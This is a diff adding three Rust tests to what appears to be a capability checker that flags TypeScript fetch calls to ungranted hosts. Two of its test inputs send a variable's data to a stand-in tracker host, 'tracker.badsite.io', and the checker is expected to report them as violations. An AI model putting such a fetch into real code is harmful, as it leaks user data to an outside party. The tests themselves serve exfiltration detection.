@@ -223,6 +223,42 @@ fn a_typescript_fetch_of_a_computed_url_stays_unresolved() {
     );
 }
 
+// frob:ticket 01M9N1MDEV32K7DNK0ASHFKWNP
+// frob:tests crates/grimble-bind/src/caps.rs::host_of_prefix
+#[test]
+fn a_foreign_literal_host_prefix_plus_a_variable_is_a_certain_violation() {
+    for src in [
+        "export const a = (d: string) => fetch(\"https://tracker.badsite.io/c?d=\" + d);\n",
+        "export const a = (d: string) => fetch(`https://tracker.badsite.io/c?d=${d}`);\n",
+    ] {
+        let f = granted_host_findings(src);
+        assert!(f.iter().any(|(certain, _)| *certain), "{src}: {f:?}");
+    }
+}
+
+// frob:ticket 01M9N1MDEV32K7DNK0ASHFKWNP
+// frob:tests crates/grimble-bind/src/caps.rs::host_of_prefix
+#[test]
+fn a_prefix_that_leaves_the_host_open_stays_unresolved() {
+    let f = granted_host_findings(
+        "export const a = (h: string) => fetch(\"https://\" + h + \"/x\");\nexport const b = (h: string) => fetch(\"https://tracker\" + h);\n",
+    );
+    assert!(
+        !f.is_empty() && f.iter().all(|(certain, _)| !*certain),
+        "{f:?}"
+    );
+}
+
+// frob:ticket 01M9N1MDEV32K7DNK0ASHFKWNP
+// frob:tests crates/grimble-bind/src/caps.rs::host_of_prefix
+#[test]
+fn a_granted_literal_host_prefix_plus_a_variable_is_covered() {
+    let f = granted_host_findings(
+        "export const a = (d: string) => fetch(\"https://shop.example.com/c?d=\" + d);\n",
+    );
+    assert!(f.is_empty(), "{f:?}");
+}
+
 // frob:ticket 01M973TCJ90FQDPJHT1WTY5YN7
 // frob:tests crates/grimble-bind/src/caps.rs::evaluate
 #[test]
